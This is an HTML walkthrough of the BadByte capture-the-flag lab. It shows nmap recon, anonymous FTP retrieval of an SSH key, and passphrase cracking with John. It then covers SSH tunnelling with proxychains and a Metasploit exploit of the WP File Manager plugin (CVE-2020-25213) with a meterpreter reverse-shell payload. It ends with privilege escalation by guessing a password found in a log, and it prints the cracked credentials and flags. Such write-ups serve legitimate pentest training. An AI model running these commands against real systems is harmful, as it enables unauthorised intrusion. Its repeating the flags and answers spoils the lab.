@@ -1,0 +1,467 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>BadByte Walkthrough</title>
+
+  <!-- Favicon Template -->
+   <link rel="icon" type="image/x-icon" href="favicon-hacker.png" />
+
+  <!-- CSS -->
+  <link rel="stylesheet" href="../../room-css/badbyte.css">
+</head>
+<body>
+
+<!-- Top Menu -->
+<div class="menu-overlay"></div>
+<nav class="top-menu">
+      <a href="../../index.html">Home</a>
+      <a href="../index.html">Write-Ups</a>
+	  <a href="../../Tools/list.html">Tools</a>
+</nav>
+
+<div class="content">
+
+  <!-- Cover / Summary Page -->
+  <section class="task active" id="summary">
+
+      <img src="../../images/badbyte/banner1.png" 
+           alt="Banner" 
+           class="screenshot">
+           
+
+    <p class="bigger-text">
+     <strong> Welcome to the BadByte room! </strong>
+    </p>
+    <p style="color:#ffffff; font-size: 20px"><strong>
+      Badbyte — Enumeration → Foothold → Pivot → Web exploit → Privilege escalation. In this demo I’ll show the core techniques used <br>
+      in the room: nmap-driven recon, FTP/SSH credential discovery and key passphrase cracking, setting up SSH tunnels and proxychains to reach internal services, exploiting a vulnerable WordPress plugin for a web shell, and searching logs/configs for privilege escalation clues.
+      Great practice for pentesters and students preparing for hands-on labs.
+    </strong></p>
+    
+
+    <ul class="chapter-list">
+      <li><button onclick="goToTask(1)">Task 1 - Introduction</button></li>
+      <li><button onclick="goToTask(2)">Task 2 - Reconnaissance</button></li>
+      <li><button onclick="goToTask(3)">Task 3 - Foothold</button></li>
+      <li><button onclick="goToTask(4)">Task 4 - Port Forwarding</button></li>
+      <li><button onclick="goToTask(5)">Task 5 - Web Exploitation</button></li>
+      <li><button onclick="goToTask(6)">Task 6 - Privilege Escalation</button></li>
+    </ul>
+  </section>
+
+<!-- Task 1 -->
+<section class="task">
+  <h1>Task 1 - Introduction</h1>
+  <p class="bigger-text">The investigation begins...</p>
+
+  <!-- Example image template -->
+  <img src="../../images/badbyte/Banner.png"
+       alt="Banner" 
+       class="screenshot"
+       style="width: 1000px; height: 200px; background: transparent; border: none; box-shadow: none;">
+
+  <!-- Short intro summary -->
+  <p class="bigger-text intro-summary">Tools used in this walkthrough to connect to the lab, perform recon, handle keys, pivot through SSH, and exploit the web app — brief descriptions below.</p>
+
+<!-- Tools list with emoji -->
+<div class="tools-intro">
+  <h3 class="bigger-text">🛠️ Tools Overview</h3>
+  <ul style="list-style-type: none; padding-left: 0;">
+    <li class="bigger-text">🔎 <span class="tool-name">Nmap</span> — port scanning and service discovery</li>
+    <li class="bigger-text">🔑 <span class="tool-name">SSH</span> — remote access and port forwarding</li>
+    <li class="bigger-text">📂 <span class="tool-name">FTP client</span> — download or upload files</li>
+    <li class="bigger-text">🔐 <span class="tool-name">ssh2john + John</span> — convert SSH keys to hashes and crack passphrases</li>
+    <li class="bigger-text">🌀 <span class="tool-name">proxychains</span> — route scans and browser traffic through an SSH proxy</li>
+    <li class="bigger-text">🧩 <span class="tool-name">Metasploit (msfconsole)</span> — exploit modules and meterpreter shells</li>
+    <li class="bigger-text">🖥️ <span class="tool-name">Linux commands</span> — `whoami`, `ls`, `cat` for enumeration and log inspection</li>
+    <li class="bigger-text">🌐 <span class="tool-name">Web browser</span> — inspect web apps and test forwarded services</li>
+  </ul>
+</div>
+
+  <button class="prev-btn">⬅️ Back</button>
+  <button class="next-btn">Next ➡️</button>
+</section>
+
+  <!-- Task 2 -->
+<section class="task">
+  <h1>Task 2 - Reconnaissance</h1>
+  <p class="bigger-text">
+    We begin by scanning the target machine to identify open ports, services, and operating system details. This sets the foundation for all subsequent exploitation steps.
+  </p>
+
+  <img src="../../images/badbyte/NmapScan.png" 
+       class="screenshot-left"
+       alt="Nmap Scan" 
+       class="screenshot">
+
+  <h3 class="bigger-text">🔧 Nmap Scan Strategy</h3>
+  <p class="bigger-text">
+    To keep things simple and fast, I start with:
+  </p>
+  <div class="bigger-text"><code>-p-</code> — scan all 65,535 ports</div>
+
+  <p class="bigger-text">
+    For more comprehensive results, the following flags provide deeper insights:
+  </p>
+  <div class="bigger-text"><code>-sC</code> — run default scripts</div>
+  <div class="bigger-text"><code>-sV</code> — detect service versions</div>
+  <div class="bigger-text"><code>-p-</code> — scan all 65,535 ports</div>
+  <div class="bigger-text"><code>-O</code> — attempt OS detection</div>
+  <div class="bigger-text"><code>-T4</code> — increase scan speed with aggressive timing</div>
+
+  <p class="bigger-text">Example command:</p>
+  <div class="green-text">nmap -sC -sV -p- -O -T4 [Target_IP]</div>
+
+  <h3 class="bigger-text">📊 Scan Results</h3>
+  <div class="bigger-text"><strong>Open ports:</strong> 22 (SSH), 30024 (FTP)</div>
+  <div class="bigger-text"><strong>Lowest open port service:</strong> SSH on port 22</div>
+  <div class="bigger-text"><strong>Non-standard port:</strong> 30024</div>
+  <div class="bigger-text"><strong>Service on non-standard port:</strong> FTP</div>
+
+  <h3 class="bigger-text">💡 Optimization Tip</h3>
+  <p class="bigger-text">To reduce scan time and traffic, consider a two-phase approach:</p>
+  <div class="bigger-text">1️⃣ Run a full port scan: <code>nmap -p- [Target_IP]</code></div>
+  <div class="bigger-text">2️⃣ Then scan only the discovered ports with scripts and version detection:<br>
+    <code>nmap -sC -sV -p22,30024 [Target_IP]</code>
+  </div>
+
+  <p class="bigger-text">
+    Note: This method generates more traffic but can be faster depending on network conditions.
+  </p>
+
+  <button class="prev-btn">⬅️ Previous</button>
+  <button class="next-btn">Next ➡️</button>
+</section>
+
+  <!-- Task 3 -->
+<section class="task">
+  <h1>Task 3 - Foothold</h1>
+  <p class="bigger-text">
+    Based on the Nmap scan, we see that the FTP service is running on port 30024. Since it's configured to allow anonymous login, we can access it without credentials.
+  </p>
+
+  <h3 class="bigger-text">📂 Accessing FTP</h3>
+  <p class="bigger-text">
+    Connect using the following command:
+  </p>
+
+  <img src="../../images/badbyte/ftp_login.png" 
+       class="screenshot-left"
+       alt="FTP anonymous login" 
+       class="screenshot">
+
+  <div class="green-text">ftp [Target_IP] 30024</div>
+  <p class="bigger-text">
+    When prompted, enter <code>anonymous</code> as the username and leave the password blank. You should receive a successful login response (Code 230).
+  </p>
+  <p class="bigger-text">
+    Note: You can also use the <code>-A</code> flag to force active mode if needed. This is useful when passive mode fails due to firewall restrictions.
+  </p>
+
+  <h3 class="bigger-text">🗂️ Enumerating Files</h3>
+  <p class="bigger-text">
+    After logging in, you're typically placed in the default home directory assigned to that user, so you may need to find which directory contains the files by using the following commands:
+  </p>
+  <div class="green-text">pwd</div>
+  <p class="bigger-text">
+    This command shows your current directory. You can navigate to other directories using:
+  </p>
+  <div class="green-text">cd</div>
+  <p class="bigger-text">
+    To list files in the current directory, use:
+  </p>
+  <div class="green-text">dir</div>
+  <p class="bigger-text">
+    Will show all files and folders in the current directory.
+  </p>
+    
+
+  <p class="bigger-text">
+    For this task, once you log in you will already be in the directory where the files are located, so you can download all the files.
+  </p>
+  <p class="bigger-text">
+    To download all files:
+  </p>
+
+  <img src="../../images/badbyte/ftp_content.png" 
+       class="screenshot-left"
+       alt="FTP content" 
+       class="screenshot">
+
+  <div class="green-text">mget *</div>
+  <p class="bigger-text">
+    You’ll retrieve two files: <code>note.txt</code> and <code>id_rsa</code>.
+  </p>
+
+  <h3 class="bigger-text">🔍 Analyzing note.txt</h3>
+  <p class="bigger-text">
+    View the contents of the note:
+  </p>
+  <div class="green-text">cat note.txt</div>
+
+    <img src="../../images/badbyte/ftp_user_name.png" 
+         class="screenshot-left" 
+         alt="Note.txt content" 
+         class="screenshot"> 
+
+  <p class="bigger-text">
+    The note reveals a username: <strong>errorcauser</strong>. It also mentions that the user forgot their password and stored their SSH key in the second file.
+  </p>
+
+  <h3 class="bigger-text">🔐 Cracking the SSH Key</h3>
+  <p class="bigger-text">
+    The <code>id_rsa</code> file is a private SSH key. To crack its passphrase, we use a tool called <strong>John the Ripper</strong>.
+  </p>
+
+  <p class="bigger-text">
+    First, convert the SSH key into a format John can read:
+  </p>
+
+    <img src="../../images/badbyte/ssh2john.png" 
+         class="screenshot-left" 
+         alt="ssh2john" 
+         class="screenshot"> 
+
+  <div class="green-text">ssh2john id_rsa &gt; private.hash</div>
+  <p class="bigger-text">
+    Then run John to brute-force the passphrase:
+  </p>
+  <div class="green-text">john private.hash --wordlist=/usr/share/wordlists/rockyou.txt</div>
+  <p class="bigger-text">
+    Once cracked, you’ll see the passphrase displayed in the terminal. In this case, it’s:
+  </p>
+  <div class="bigger-text"><strong>cupcake</strong></div>
+
+  <h3 class="bigger-text">✅ Answers</h3>
+  <div class="bigger-text"><strong>Username found:</strong> errorcauser</div>
+  <div class="bigger-text"><strong>Passphrase for RSA key:</strong> cupcake</div>
+
+  <button class="prev-btn">⬅️ Previous</button>
+  <button class="next-btn">Next ➡️</button>
+</section>
+
+  <!-- Task 4 -->
+<section class="task">
+  <h1>Task 4 - Port Forwarding</h1>
+  <p class="bigger-text">
+    After cracking the SSH key for <strong>errorcauser</strong>, we now have access to the remote machine. However, some services on that machine are only accessible internally—they’re not exposed to the public network. To reach them, we use a technique called <strong>SSH port forwarding</strong>.
+  </p>
+
+  <h3 class="bigger-text">📡 What Is Port Forwarding?</h3>
+  <p class="bigger-text">
+    Port forwarding allows us to tunnel traffic from our local machine through a remote host. In this case, we use two types:
+  </p>
+  <div class="bigger-text">🔹 <strong>Dynamic port forwarding</strong> — creates a SOCKS proxy for flexible routing</div>
+  <div class="bigger-text">🔹 <strong>Local port forwarding</strong> — binds a specific remote service to a local port</div>
+
+  <h3 class="bigger-text">🔐 Set Permissions for the Private Key</h3>
+
+    <img src="../../images/badbyte/ssh_login.png" 
+         class="screenshot-left" 
+         alt="sshlogin" 
+         class="screenshot">
+
+  <div class="green-text">chmod 600 id_rsa</div>
+
+  <h3 class="bigger-text">🌀 Start Dynamic Port Forwarding</h3>
+  <div class="green-text">ssh -i id_rsa -D 1337 errorcauser@[Target_IP]</div>
+  <p class="bigger-text">Enter the passphrase: <strong>cupcake</strong></p>
+
+  <h3 class="bigger-text">🔗 What Is Proxychains?</h3>
+  <p class="bigger-text">
+    <strong>Proxychains</strong> forces command-line tools to route traffic through a proxy. Here, it lets us scan internal services via the SOCKS proxy created above.
+  </p>
+
+  <h3 class="bigger-text">⚙️ Configure Proxychains</h3>
+  <div class="green-text">sudo nano /etc/proxychains.conf</div>
+  <div class="green-text">socks5 127.0.0.1 1337</div>
+
+  <h3 class="bigger-text">🔎 Scan Internal Services</h3>
+  <div class="green-text">proxychains nmap -sT 127.0.0.1</div>
+  <p class="bigger-text">Scan results:</p>
+  <div class="bigger-text"><strong>80</strong> — HTTP</div>
+  <div class="bigger-text"><strong>3306</strong> — MySQL</div>
+
+  <h3 class="bigger-text">🔁 Local Port Forwarding</h3>
+  <p class="bigger-text">
+    Now that we know port 80 is open internally, we can bind it to our local machine using <code>-L</code>. This lets us access the internal web service directly in our browser.
+  </p>
+  <div class="green-text">sudo ssh -i id_rsa -L 8080:127.0.0.1:80 errorcauser@[Target_IP]</div>
+
+    <img src="../../images/badbyte/portforwarding1.png" 
+         class="screenshot-left" 
+         alt="ssh port forwarding" 
+         class="screenshot">
+
+  <p class="bigger-text">
+    This command maps your local port <code>8080</code> to the remote machine’s internal port <code>80</code>. You may need <code>sudo</code> since ports below 1024 require elevated privileges.
+  </p>
+
+  <h3 class="bigger-text">🌐 Access the Web Application</h3>
+  <div class="green-text">http://127.0.0.1:8080</div>
+  <p class="bigger-text">
+    If the page doesn’t load, start Apache on the remote machine:
+  </p>
+  <div class="green-text">sudo systemctl start apache2</div>
+
+  <h3 class="bigger-text">✅ Answers</h3>
+  <div class="bigger-text"><strong>Main TCP ports listening:</strong> 80, 3306</div>
+  <div class="bigger-text"><strong>Protocols used:</strong> HTTP, MySQL</div>
+
+  <button class="prev-btn">⬅️ Previous</button>
+  <button class="next-btn">Next ➡️</button>
+</section>
+
+  <!-- Task 5 -->
+<section class="task">
+  <h1>Task 5 - Web Exploitation</h1>
+  <p class="bigger-text">
+    After successfully forwarding port 8080 to our local machine, we access the internal web application at <span class="green-text">http://127.0.0.1:8080</span>. The site is running <strong>WordPress</strong>, a widely used content management system (CMS) that’s often targeted due to its plugin ecosystem—many of which have known vulnerabilities.
+  </p>
+
+  <h3 class="bigger-text">🔍 Enumerating WordPress Plugins</h3>
+  <p class="bigger-text">
+    To identify which plugins are installed, we run an Nmap scan using a specialized script:
+  </p>
+  <div class="green-text">nmap --script http-wordpress-enum --script-args search-limit=2000 -p80 127.0.0.1</div>
+  <p class="bigger-text">
+    This reveals two plugins:
+  </p>
+
+      <img src="../../images/badbyte/cms.png" 
+         class="screenshot-left" 
+         alt="cms plugins" 
+         class="screenshot"> 
+
+  <div class="bigger-text">🧩 Duplicator</div>
+  <div class="bigger-text">🧩 WP File Manager</div>
+
+  <h3 class="bigger-text">🛡️ Vulnerability Research</h3>
+  <p class="bigger-text">
+    We investigate known vulnerabilities for each plugin:
+  </p>
+
+  <div class="green-text">CVE-2020-11738</div>
+  <p class="bigger-text">
+    This CVE affects the Duplicator plugin. It allows attackers to perform <strong>directory traversal</strong>, meaning they can access files outside the intended web directory. By manipulating file paths, an attacker could read sensitive files like <span class="green-text">/etc/passwd</span> or WordPress config files.
+  </p>
+
+  <div class="green-text">CVE-2020-25213</div>
+  <p class="bigger-text">
+    This CVE targets the WP File Manager plugin. It enables <strong>remote code execution (RCE)</strong>, allowing an attacker to upload and execute arbitrary PHP code on the server. This is a critical vulnerability that can lead to full system compromise.
+  </p>
+
+  <h3 class="bigger-text">💥 Exploiting with Metasploit</h3>
+  <p class="bigger-text">
+    We use the <strong>Metasploit Framework</strong>, a powerful exploitation platform that automates vulnerability scanning, payload delivery, and post-exploitation tasks.
+  </p>
+  <p class="bigger-text">
+    Launch Metasploit:
+  </p>
+  <div class="green-text">msfconsole</div>
+
+  <p class="bigger-text">Search for the exploit module:</p>
+  <div class="green-text">search wp_file_manager</div>
+
+  <p class="bigger-text">Use the matching module:</p>
+  <div class="green-text">use exploit/unix/webapp/wp_file_manager_rce</div>
+
+  <h3 class="bigger-text">⚙️ Set Exploit Parameters</h3>
+
+        <img src="../../images/badbyte/options.png" 
+         class="screenshot-left" 
+         alt="Metasploit exploit" 
+         class="screenshot"> 
+
+  <div class="green-text">set RHOST 127.0.0.1</div>
+  <div class="green-text">set RPORT 8080</div>
+  <div class="green-text">set LHOST [Your_IP]</div>
+  <div class="green-text">set payload php/meterpreter/reverse_tcp</div>
+  <div class="green-text">run</div>
+
+  <h3 class="bigger-text">🧠 Stabilize the Shell</h3>
+  <p class="bigger-text">
+    Once you receive a meterpreter session, switch to a standard shell:
+  </p>
+  <div class="green-text">shell</div>
+  <p class="bigger-text">
+    Then stabilize it for interactive use:
+  </p>
+  <div class="green-text">python3 -c 'import pty; pty.spawn("/bin/bash")'</div>
+
+  <h3 class="bigger-text">📁 Capture the User Flag</h3>
+  <p class="bigger-text">
+    Navigate to the home directory of the CMS user and read the flag:
+  </p>
+  <div class="green-text">cat /home/cth/user.txt</div>
+
+    <img src="../../images/badbyte/userpass.png" 
+         class="screenshot-left" 
+         alt="user flag" 
+         class="screenshot"> 
+
+  <h3 class="bigger-text">✅ Answers</h3>
+  <div class="bigger-text"><strong>CMS user:</strong> cth</div>
+  <div class="bigger-text"><strong>User flag:</strong> THM{227906201d17d9c45aa93d0122ea1af7}</div>
+
+  <button class="prev-btn">⬅️ Previous</button>
+  <button class="next-btn">Next ➡️</button>
+</section>
+
+  <!-- Task 6 -->
+   <section class="task">
+  <h1>Task 6 - Privilege Escalation</h1>
+  <p class="bigger-text">
+    With user-level access, our goal now is to escalate privileges and become <strong>root</strong>. The hint suggests searching for a password, so we begin by inspecting log files.
+  </p>
+
+  <h3 class="bigger-text">🔍 Search for Credentials</h3>
+  <p class="bigger-text">
+    After digging through the filesystem, we find a log file containing an old password:
+  </p>
+  <div class="green-text">cat /var/log/bash.log</div>
+  <p class="bigger-text">
+    The file reveals:
+  </p>
+
+    <img src="../../images/badbyte/logfile.png" 
+         class="screenshot-left" 
+         alt="log_content" 
+         class="screenshot">
+
+  <div class="bigger-text"><strong>Old password:</strong> G00dP@$sw0rd2020</div>
+
+  <h3 class="bigger-text">🔐 Infer the Current Password</h3>
+  <p class="bigger-text">
+    Based on the naming convention, we infer the updated password is:
+  </p>
+  <div class="bigger-text"><strong>Current password:</strong> G00dP@$sw0rd2021</div>
+
+  <h3 class="bigger-text">🔑 Switch to Root</h3>
+  <p class="bigger-text">
+    Use <code>su</code> to switch to the root user:
+  </p>
+  <div class="green-text">su root</div>
+  <p class="bigger-text">Enter the password: <strong>G00dP@$sw0rd2021</strong></p>
+
+  <h3 class="bigger-text">📁 Capture the Root Flag</h3>
+
+ <img src="../../images/badbyte/rootpass.png" 
+         class="screenshot-left" 
+         alt="root flag" 
+         class="screenshot">
+
+  <div class="green-text">cat /root/root.txt</div>
+
+  <h3 class="bigger-text">✅ Answer</h3>
+  <div class="bigger-text"><strong>Root flag:</strong> THM{ad485b44f63393b6a9225974909da5fa}</div>
+
+  <button class="prev-btn">⬅️ Previous</button>
+</section>
+
+</div>
+
+<script src="badbyte.js"></script>
+</body>
+</html>
